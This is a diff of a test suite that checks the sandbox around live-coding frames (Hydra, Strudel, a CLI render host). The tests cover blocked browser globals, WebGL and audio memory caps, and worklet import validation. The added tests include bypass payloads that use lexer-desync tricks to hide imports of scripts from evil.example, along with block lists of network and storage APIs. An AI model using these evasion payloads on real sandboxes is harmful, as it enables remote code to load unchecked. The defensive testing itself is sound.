@@ -586,8 +586,38 @@ test("Hydra frame enforces 4096 cap across direct canvas, DOM attribute, Offscre
         let csBlocked = false;
         try { probe.captureStream(); } catch { csBlocked = true; }
         if (!csBlocked) throw new Error("HYDRA_CAPTURESTREAM_NOT_BLOCKED");
-        for (const k of ["WebSocketStream","WebTransport","EventSource","cookieStore","webkitRequestFileSystem","webkitResolveLocalFileSystemURL","FileSystemWritableFileStream","navigation","speechSynthesis","SpeechSynthesisUtterance","MediaStream","MediaStreamTrack","RTCDataChannel","EyeDropper","Serial","USB","HID","Bluetooth","BarcodeDetector"]) {
+        for (const k of ["WebSocketStream","WebTransport","EventSource","cookieStore","webkitRequestFileSystem","webkitResolveLocalFileSystemURL","FileSystemWritableFileStream","navigation","speechSynthesis","SpeechSynthesisUtterance","MediaStream","MediaStreamTrack","RTCDataChannel","EyeDropper","Serial","USB","HID","Bluetooth","BarcodeDetector","CompressionStream","DecompressionStream","FontFace"]) {
           if (typeof globalThis[k] !== "undefined") throw new Error("HYDRA_PASS16_GLOBAL_PRESENT:" + k);
+        }
+        let fontAddBlocked = false;
+        try { document.fonts.add({}); } catch { fontAddBlocked = true; }
+        if (!fontAddBlocked) throw new Error("HYDRA_FONTFACESET_ADD_NOT_BLOCKED");
+        // WebGL unbound FBO deleteTexture / deleteRenderbuffer must NOT free VRAM budget while FBO still retains attachments.
+        if (gl) {
+          const retainedFbs = [];
+          let fboTexRetainBlocked = false;
+          try {
+            for (let i = 0; i < 14; i++) {
+              const fb = gl.createFramebuffer();
+              gl.bindFramebuffer(gl.FRAMEBUFFER, fb);
+              const t = gl.createTexture();
+              gl.bindTexture(gl.TEXTURE_2D, t);
+              gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, 4096, 4096, 0, gl.RGBA, gl.UNSIGNED_BYTE, null);
+              gl.framebufferTexture2D(gl.FRAMEBUFFER, gl.COLOR_ATTACHMENT0, gl.TEXTURE_2D, t, 0);
+              gl.bindFramebuffer(gl.FRAMEBUFFER, null);
+              gl.bindTexture(gl.TEXTURE_2D, null);
+              gl.deleteTexture(t);
+              retainedFbs.push(fb);
+            }
+          } catch { fboTexRetainBlocked = true; }
+          for (const fb of retainedFbs) gl.deleteFramebuffer(fb);
+          if (!fboTexRetainBlocked || retainedFbs.length === 0) throw new Error("HYDRA_WEBGL_FBO_TEX_DELETE_BYPASS");
+          // Deleting FBOs must release the retained VRAM budget so subsequent allocation succeeds with NO_ERROR.
+          const postTex = gl.createTexture();
+          gl.bindTexture(gl.TEXTURE_2D, postTex);
+          gl.texImage2D(gl.TEXTURE_2D, 0, gl.RGBA, 1024, 1024, 0, gl.RGBA, gl.UNSIGNED_BYTE, null);
+          gl.deleteTexture(postTex);
+          if (gl.getError() !== gl.NO_ERROR) throw new Error("HYDRA_WEBGL_SPURIOUS_GL_ERROR");
         }
         for (const p of ["wakeLock","geolocation","vibrate","share","canShare","getBattery","keyboard","presentation","managed","xr"]) {
           if (navigator[p] !== undefined) throw new Error("HYDRA_PASS16_NAV_PRESENT:" + p);
@@ -1383,6 +1413,38 @@ test("Strudel frame blocks child-iframe WebRTC escapes, post-cycle-1 Cyclist flo
       for (const cv of convs) cv.buffer = null;
       const afterClearConv = new ConvolverNode(reopened, { buffer: reuseIr });
       afterClearConv.buffer = null;
+      // WaveShaperNode constructor plain JS Array & iterable curves must obey MAX_WAVESHAPER_CURVE_LENGTH (262,144).
+      let wsArrayBlocked = false;
+      try {
+        new WaveShaperNode(reopened, { curve: new Array(300_000).fill(0) });
+      } catch {
+        wsArrayBlocked = true;
+      }
+      const wsValidArr = new WaveShaperNode(reopened, { curve: [-1, 0, 1] });
+      const wsValidArrOk = wsValidArr.curve !== null && wsValidArr.curve.length === 3;
+      wsValidArr.curve = null;
+      // AudioParam.setValueCurveAtTime must cap per-curve length, enforce cumulative 32M budget, and release on cancelScheduledValues.
+      const curveGain = reopened.createGain();
+      let paramHugeBlocked = false;
+      try {
+        curveGain.gain.setValueCurveAtTime(new Float32Array(300_000), 1, 1);
+      } catch {
+        paramHugeBlocked = true;
+      }
+      const curveChunk = new Float32Array(262_144);
+      let paramCumBlocked = false;
+      let paramCalls = 0;
+      try {
+        for (let i = 0; i < 150; i++) {
+          curveGain.gain.setValueCurveAtTime(curveChunk, i * 2 + 1, 1);
+          paramCalls++;
+        }
+      } catch {
+        paramCumBlocked = true;
+      }
+      curveGain.gain.cancelScheduledValues(0);
+      curveGain.gain.setValueCurveAtTime(new Float32Array([0, 1]), 1, 1);
+      curveGain.gain.cancelScheduledValues(0);
       // Escalating channelCount on a 20s DelayNode beyond remaining 32M budget must be rejected.
       const bigDelay = reopened.createDelay(20);
       const keepDelayBuf = reopened.createBuffer(1, 10_000_000, 48000);
@@ -1406,6 +1468,17 @@ test("Strudel frame blocks child-iframe WebRTC escapes, post-cycle-1 Cyclist flo
       }
       const pwKeptCount = pwKept.length;
       pwKept.length = 0;
+      // CompressionStream, DecompressionStream, FontFace, and FontFaceSet.add must be disabled in Strudel.
+      const blockedPass17Globals =
+        typeof (globalThis as Record<string, unknown>).CompressionStream === "undefined" &&
+        typeof (globalThis as Record<string, unknown>).DecompressionStream === "undefined" &&
+        typeof (globalThis as Record<string, unknown>).FontFace === "undefined";
+      let strudelFontAddBlocked = false;
+      try {
+        document.fonts.add({} as FontFace);
+      } catch {
+        strudelFontAddBlocked = true;
+      }
       await reopened.close();
       return {
         blocked,
@@ -1421,6 +1494,13 @@ test("Strudel frame blocks child-iframe WebRTC escapes, post-cycle-1 Cyclist flo
         convsCreated,
         chEscBlocked,
         keepLen: keepDelayBuf.length,
+        wsArrayBlocked,
+        wsValidArrOk,
+        paramHugeBlocked,
+        paramCumBlocked,
+        paramCalls,
+        blockedPass17Globals,
+        strudelFontAddBlocked,
       };
     });
     assert.equal(ctxCapCheck.blocked, true, "simultaneous open AudioContexts must be capped");
@@ -1436,6 +1516,13 @@ test("Strudel frame blocks child-iframe WebRTC escapes, post-cycle-1 Cyclist flo
     assert.ok(ctxCapCheck.convsCreated > 0 && ctxCapCheck.convsCreated < 10, `unexpected ConvolverNode count: ${ctxCapCheck.convsCreated}`);
     assert.equal(ctxCapCheck.chEscBlocked, true, "DelayNode channelCount escalation beyond budget must be blocked");
     assert.equal(ctxCapCheck.keepLen, 10_000_000);
+    assert.equal(ctxCapCheck.wsArrayBlocked, true, "WaveShaperNode plain JS Array curve > 262,144 must be rejected");
+    assert.equal(ctxCapCheck.wsValidArrOk, true, "valid WaveShaperNode JS Array curve must succeed");
+    assert.equal(ctxCapCheck.paramHugeBlocked, true, "AudioParam.setValueCurveAtTime > 262,144 must be rejected");
+    assert.equal(ctxCapCheck.paramCumBlocked, true, "repeated AudioParam.setValueCurveAtTime calls must hit cumulative 32M budget");
+    assert.ok(ctxCapCheck.paramCalls > 0 && ctxCapCheck.paramCalls < 150, `unexpected setValueCurveAtTime call count: ${ctxCapCheck.paramCalls}`);
+    assert.equal(ctxCapCheck.blockedPass17Globals, true, "CompressionStream/DecompressionStream/FontFace must be disabled in Strudel");
+    assert.equal(ctxCapCheck.strudelFontAddBlocked, true, "FontFaceSet.add must be disabled in Strudel");
 
     // 2. Post-cycle-1 explosion (silent on cycle 0, 12,000 events/cycle on cycle 1) must trip live guard and auto-hush.
     const r2 = await evalStrudel(
@@ -1502,9 +1589,12 @@ test("CLI render host initScript blocks child-iframe WebRTC escapes, cumulative 
           try { document.body.innerHTML = '<iframe></iframe>'; } catch { htmlBlocked = true; }
           if (!htmlBlocked) throw new Error('CLI_INNERHTML_NOT_BLOCKED');
           if (typeof DOMParser !== 'undefined' || typeof XSLTProcessor !== 'undefined' || typeof WebAssembly !== 'undefined') throw new Error('CLI_GLOBALS_PRESENT');
-          for (const k of ['AudioData','VideoFrame','ImageDecoder','AudioDecoder','VideoDecoder','AudioEncoder','VideoEncoder','EncodedAudioChunk','EncodedVideoChunk','MediaRecorder','MediaSource','ManagedMediaSource','indexedDB','caches','localStorage','sessionStorage','BroadcastChannel','Notification','PaymentRequest','WebSocketStream','WebTransport','EventSource','cookieStore','webkitRequestFileSystem','webkitResolveLocalFileSystemURL','FileSystemWritableFileStream','navigation','speechSynthesis','SpeechSynthesisUtterance','MediaStream','MediaStreamTrack','RTCDataChannel','EyeDropper','Serial','USB','HID','Bluetooth','BarcodeDetector']) {
+          for (const k of ['AudioData','VideoFrame','ImageDecoder','AudioDecoder','VideoDecoder','AudioEncoder','VideoEncoder','EncodedAudioChunk','EncodedVideoChunk','MediaRecorder','MediaSource','ManagedMediaSource','indexedDB','caches','localStorage','sessionStorage','BroadcastChannel','Notification','PaymentRequest','WebSocketStream','WebTransport','EventSource','cookieStore','webkitRequestFileSystem','webkitResolveLocalFileSystemURL','FileSystemWritableFileStream','navigation','speechSynthesis','SpeechSynthesisUtterance','MediaStream','MediaStreamTrack','RTCDataChannel','EyeDropper','Serial','USB','HID','Bluetooth','BarcodeDetector','CompressionStream','DecompressionStream','FontFace']) {
             if (typeof globalThis[k] !== 'undefined') throw new Error('CLI_BLOCKED_GLOBAL_PRESENT:' + k);
           }
+          let cliFontAddBlocked = false;
+          try { document.fonts.add({}); } catch { cliFontAddBlocked = true; }
+          if (!cliFontAddBlocked) throw new Error('CLI_FONTFACESET_ADD_NOT_BLOCKED');
           for (const p of ['gpu','storage','locks','clipboard','mediaDevices','bluetooth','usb','hid','serial','credentials','wakeLock','geolocation','vibrate','share','canShare','getBattery','keyboard','presentation','managed','xr']) {
             if (navigator[p] !== undefined) throw new Error('CLI_NAV_PROP_PRESENT:' + p);
           }
@@ -1536,6 +1626,45 @@ test("CLI render host initScript blocks child-iframe WebRTC escapes, cumulative 
             try { cgl.bufferData(cgl.ARRAY_BUFFER, '67108864', cgl.STATIC_DRAW); } catch { cbufStrBlocked = true; }
             if (!cbufStrBlocked) throw new Error('CLI_WEBGL_BUF_STR_NOT_BLOCKED');
             cgl.deleteBuffer(cbuf);
+            // Unbound FBO renderbuffer delete & WebGL2 VAO buffer delete must stay budgeted until container deletion.
+            const cfbs = [];
+            let cliFboRbBlocked = false;
+            try {
+              for (let i = 0; i < 14; i++) {
+                const fb = cgl.createFramebuffer();
+                cgl.bindFramebuffer(cgl.FRAMEBUFFER, fb);
+                const crb = cgl.createRenderbuffer();
+                cgl.bindRenderbuffer(cgl.RENDERBUFFER, crb);
+                cgl.renderbufferStorage(cgl.RENDERBUFFER, cgl.RGBA8 || cgl.RGBA4, 4096, 4096);
+                cgl.framebufferRenderbuffer(cgl.FRAMEBUFFER, cgl.COLOR_ATTACHMENT0, cgl.RENDERBUFFER, crb);
+                cgl.bindFramebuffer(cgl.FRAMEBUFFER, null);
+                cgl.bindRenderbuffer(cgl.RENDERBUFFER, null);
+                cgl.deleteRenderbuffer(crb);
+                cfbs.push(fb);
+              }
+            } catch { cliFboRbBlocked = true; }
+            for (const fb of cfbs) cgl.deleteFramebuffer(fb);
+            if (!cliFboRbBlocked || cfbs.length === 0) throw new Error('CLI_WEBGL_FBO_RB_DELETE_BYPASS');
+            if (typeof cgl.createVertexArray === 'function') {
+              const cvaos = [];
+              let cliVaoBlocked = false;
+              try {
+                for (let i = 0; i < 26; i++) {
+                  const vao = cgl.createVertexArray();
+                  cgl.bindVertexArray(vao);
+                  const vb = cgl.createBuffer();
+                  cgl.bindBuffer(cgl.ARRAY_BUFFER, vb);
+                  cgl.bufferData(cgl.ARRAY_BUFFER, 32 * 1024 * 1024, cgl.STATIC_DRAW);
+                  cgl.vertexAttribPointer(0, 4, cgl.FLOAT, false, 0, 0);
+                  cgl.bindVertexArray(null);
+                  cgl.bindBuffer(cgl.ARRAY_BUFFER, null);
+                  cgl.deleteBuffer(vb);
+                  cvaos.push(vao);
+                }
+              } catch { cliVaoBlocked = true; }
+              for (const vao of cvaos) cgl.deleteVertexArray(vao);
+              if (!cliVaoBlocked || cvaos.length === 0) throw new Error('CLI_WEBGL_VAO_DELETE_BYPASS');
+            }
           }
           let cliCsBlocked = false;
           try { cc.captureStream(); } catch { cliCsBlocked = true; }
@@ -1662,6 +1791,10 @@ test("CLI render host initScript blocks child-iframe WebRTC escapes, cumulative 
       let crossDepBlocked = false;
       let dataDepBlocked = false;
       let bigBlocked = false;
+      let fnExprHiddenDepBlocked = false;
+      let classExprHiddenDepBlocked = false;
+      let ofHiddenDepBlocked = false;
+      let fnExprNestedDynBlocked = false;
       try {
         Array.prototype[Symbol.iterator] = (function* () {
           yield "throw new Error('CLI_TAMPERED_ITER');";
@@ -1713,13 +1846,70 @@ test("CLI render host initScript blocks child-iframe WebRTC escapes, cumulative 
         } finally {
           URL.revokeObjectURL(bigUrl);
         }
+        // Expression/division lexer desync bypass attempts (FunctionExpression, ClassExpression, identifier `of`) must NOT hide imports!
+        const fnExprHiddenUrl = URL.createObjectURL(
+          new Blob(['const f = function() {} / 1; import "data:text\\u002fjavascript,1" //'], { type: "text/javascript" }),
+        );
+        try {
+          await ac.audioWorklet.addModule(fnExprHiddenUrl);
+        } catch {
+          fnExprHiddenDepBlocked = true;
+        } finally {
+          URL.revokeObjectURL(fnExprHiddenUrl);
+        }
+        const classExprHiddenUrl = URL.createObjectURL(
+          new Blob(['const C = class {} / 1; import "https:\\u002f\\u002fevil.example\\u002fx.js" //'], { type: "text/javascript" }),
+        );
+        try {
+          await ac.audioWorklet.addModule(classExprHiddenUrl);
+        } catch {
+          classExprHiddenDepBlocked = true;
+        } finally {
+          URL.revokeObjectURL(classExprHiddenUrl);
+        }
+        const ofHiddenUrl = URL.createObjectURL(
+          new Blob(['const of = 2; const x = of / 1; import "https:\\u002f\\u002fevil.example\\u002fy.js" //'], { type: "text/javascript" }),
+        );
+        try {
+          await ac.audioWorklet.addModule(ofHiddenUrl);
+        } catch {
+          ofHiddenDepBlocked = true;
+        } finally {
+          URL.revokeObjectURL(ofHiddenUrl);
+        }
+        // Even a same-origin blob hidden behind `const f = function() {} / 1; import ...` must be analyzed (blocking dynamic import inside it!).
+        const nestedDynBlob = URL.createObjectURL(
+          new Blob(['export const x = () => import("https://evil.example/z.js");'], { type: "text/javascript" }),
+        );
+        const fnExprOuterBlob = URL.createObjectURL(
+          new Blob([`const f = function() {} / 1; import "${nestedDynBlob.replace(/\//g, "\\u002f")}" //`], { type: "text/javascript" }),
+        );
+        try {
+          await ac.audioWorklet.addModule(fnExprOuterBlob);
+        } catch {
+          fnExprNestedDynBlocked = true;
+        } finally {
+          URL.revokeObjectURL(fnExprOuterBlob);
+          URL.revokeObjectURL(nestedDynBlob);
+        }
       } finally {
         Array.prototype[Symbol.iterator] = origArrIter;
         if (origProtoDesc) Object.defineProperty(URL.prototype, "protocol", origProtoDesc);
         URL.revokeObjectURL(mainUrl);
         URL.revokeObjectURL(subUrl);
       }
-      return { mainUrl, probeMsg, crossOriginBlocked, crossDepBlocked, dataDepBlocked, bigBlocked };
+      return {
+        mainUrl,
+        probeMsg,
+        crossOriginBlocked,
+        crossDepBlocked,
+        dataDepBlocked,
+        bigBlocked,
+        fnExprHiddenDepBlocked,
+        classExprHiddenDepBlocked,
+        ofHiddenDepBlocked,
+        fnExprNestedDynBlocked,
+      };
     });
     assert.deepEqual(cliWorkletCheck.probeMsg, {
       hoistedWasm: "undefined",
@@ -1732,6 +1922,10 @@ test("CLI render host initScript blocks child-iframe WebRTC escapes, cumulative 
     assert.equal(cliWorkletCheck.crossDepBlocked, true, "CLI render host must block cross-origin static re-export dependencies");
     assert.equal(cliWorkletCheck.dataDepBlocked, true, "CLI render host must reject static data: dependencies during validation");
     assert.equal(cliWorkletCheck.bigBlocked, true, "CLI render host must block >2 MiB worklet modules");
+    assert.equal(cliWorkletCheck.fnExprHiddenDepBlocked, true, "FunctionExpression division must not hide static worklet imports");
+    assert.equal(cliWorkletCheck.classExprHiddenDepBlocked, true, "ClassExpression division must not hide static worklet imports");
+    assert.equal(cliWorkletCheck.ofHiddenDepBlocked, true, "identifier `of` division must not hide static worklet imports");
+    assert.equal(cliWorkletCheck.fnExprNestedDynBlocked, true, "transitive same-origin blob after FunctionExpression division must still be analyzed");
 
     // Drive-by <a download> triggers must be cancelled by the render host (acceptDownloads: false + download handler).
     const beforeFailures = host.stats.failures.length;
